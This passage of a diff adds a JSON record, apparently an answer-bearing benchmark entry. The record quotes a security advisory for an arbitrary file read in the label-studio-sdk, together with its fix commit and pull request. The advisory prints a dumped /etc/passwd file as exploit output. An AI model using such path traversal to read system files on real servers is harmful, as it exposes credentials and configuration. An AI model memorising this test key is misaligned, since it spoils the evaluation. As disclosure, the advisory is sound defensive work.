contents:\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:x:5:60:games:/usr/games:/usr/sbin/nologin\nman:x:6:12:man:/var/cache/man:/usr/sbin/nologin\nlp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin\nmail:x:8:8:mail:/var/mail:/usr/sbin/nologin\nnews:x:9:9:news:/var/spool/news:/usr/sbin/nologin\nuucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin\nproxy:x:13:13:proxy:/bin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nbackup:x:34:34:backup:/var/backups:/usr/sbin/nologin\nlist:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin\nirc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin\ngnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\n_apt:x:100:65534::/nonexistent:/usr/sbin/nologin\nnginx:x:999:999:nginx user:/nonexistent:/usr/sbin/nologin\n```\n\n## Mitigations\n- Validate and sanitize file paths\n- Add an allowlist of directories and file types\n- Implement file access controls\n- Use randomized file names and secure file storage abstraction\n\n## Impact\nAuthentication-required vulnerability allowing arbitrary file reads from the server filesystem. Potential exposure of sensitive information like configuration files, credentials, and confidential data.",
+          "source": "https://api.osv.dev/v1/vulns/GHSA-rgv9-w7jp-m23g"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "4a9715c6b0b619371e89c09ea8d1c86ce5c880df",
+      "authored_at": "2025-01-29T22:02:31Z",
+      "committed_at": "2025-01-29T22:02:31Z",
+      "message": "fix: LEAP-1812: Check the path for resource downloading (#402)",
+      "url": "https://github.com/HumanSignal/label-studio-sdk/commit/4a9715c6b0b619371e89c09ea8d1c86ce5c880df"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 402,
+        "url": "https://github.com/HumanSignal/label-studio-sdk/pull/402",
+        "title": "fix: LEAP-1812: Check the path for resource downloading",
+        "body": "",
+        "merged_at": "2025-01-29T22:02:31Z",
+        "merge_commit_sha": "4a9715c6b0b619371e89c09ea8d1c86ce5c880df"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-14T03:36:36+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
